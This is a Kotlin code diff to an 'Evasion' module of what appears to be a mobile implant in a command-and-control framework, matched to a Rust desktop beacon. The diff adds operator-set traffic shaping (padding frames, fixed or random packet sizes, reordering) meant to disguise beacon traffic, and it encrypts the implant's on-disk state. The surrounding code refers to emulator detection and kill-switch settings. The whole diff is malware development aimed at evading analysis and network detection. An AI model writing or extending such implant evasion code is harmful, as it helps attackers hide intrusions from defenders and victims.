@@ -94,6 +94,10 @@ object Evasion {
         val killUptimeHours: Long = 0,
         val killMarker: String = "",
         val killNote: String = "",
+        val shapeMode: String = "off",
+        val shapeSize: Long = 1024,
+        val shapePadEvery: Long = 0,
+        val shapeReorder: Boolean = false,
     )
 
     // -----------------------------------------------------------------------
@@ -255,7 +259,9 @@ object Evasion {
         val file = File(stateDir, STATE_FILE)
         if (!file.exists()) return State()
         return try {
-            val map = Upk.decode(file.readBytes()) as? Upk.MapV ?: return State()
+            val bytes = file.readBytes()
+            val plain = if (Vault.isVaulted(bytes)) Vault.decrypt(bytes) else bytes
+            val map = Upk.decode(plain) as? Upk.MapV ?: return State()
             State(
                 silenceOnEmulator = map.entries["silence_on_emulator"]?.flag() ?: false,
                 slowOnEmulator = map.entries["slow_on_emulator"]?.flag() ?: true,
@@ -270,6 +276,10 @@ object Evasion {
                 killUptimeHours = map.entries["kill_uptime_hours"]?.long() ?: 0,
                 killMarker = map.entries["kill_marker"]?.text() ?: "",
                 killNote = map.entries["kill_note"]?.text() ?: "",
+                shapeMode = map.entries["shape_mode"]?.text() ?: "off",
+                shapeSize = map.entries["shape_size"]?.long() ?: 1024,
+                shapePadEvery = map.entries["shape_pad_every"]?.long() ?: 0,
+                shapeReorder = map.entries["shape_reorder"]?.flag() ?: false,
             )
         } catch (e: Exception) {
             // A state file that cannot be read is not a reason to stop: the
@@ -298,14 +308,52 @@ object Evasion {
                 "kill_uptime_hours" to Upk.num(state.killUptimeHours),
                 "kill_marker" to Upk.str(state.killMarker),
                 "kill_note" to Upk.str(state.killNote),
+                "shape_mode" to Upk.str(state.shapeMode),
+                "shape_size" to Upk.num(state.shapeSize),
+                "shape_pad_every" to Upk.num(state.shapePadEvery),
+                "shape_reorder" to Upk.bool(state.shapeReorder),
             )
             val tmp = File(file.parentFile, "$STATE_FILE.tmp")
-            tmp.writeBytes(Upk.encode(value))
+            tmp.writeBytes(Vault.encrypt(Upk.encode(value)))
             tmp.renameTo(file)
         } catch (e: Exception) {
             // The state is a convenience, not a requirement.
         }
     }
+
+    // -----------------------------------------------------------------------
+    // The shape of the traffic
+    // -----------------------------------------------------------------------
+
+    /**
+     * Apply the operator's shaping.
+     *
+     * The same four settings the desktop beacon takes (see `set_shaping` in
+     * `implant/rust/src/evade.rs`), and the same words back: the mode, the
+     * bucket, how often a padding frame is sent, and whether the batch is
+     * shuffled before it runs.
+     */
+    fun setShaping(state: State, args: Upk): Pair<State, String> {
+        val mode = args.field("mode")?.text() ?: state.shapeMode
+        if (mode != "off" && mode != "random" && mode != "fixed") {
+            throw IllegalArgumentException("evade.shape: unknown mode $mode (off|random|fixed)")
+        }
+        var updated = state.copy(shapeMode = mode)
+        args.field("size")?.long()?.let { updated = updated.copy(shapeSize = it) }
+        args.field("pad_every")?.long()?.let { updated = updated.copy(shapePadEvery = it) }
+        args.field("reorder")?.flag()?.let { updated = updated.copy(shapeReorder = it) }
+        val text = "shaping: mode ${updated.shapeMode}, size ${updated.shapeSize}, " +
+            "a padding frame every ${updated.shapePadEvery}, reorder ${updated.shapeReorder}\n"
+        return updated to text
+    }
+
+    /** The shaping as an upk value, the same shape the desktop beacon sends. */
+    fun shapingValue(state: State): Upk = Upk.map(
+        "mode" to Upk.str(state.shapeMode),
+        "size" to Upk.num(state.shapeSize),
+        "pad_every" to Upk.num(state.shapePadEvery),
+        "reorder" to Upk.bool(state.shapeReorder),
+    )
 
     // -----------------------------------------------------------------------
     // The schedule
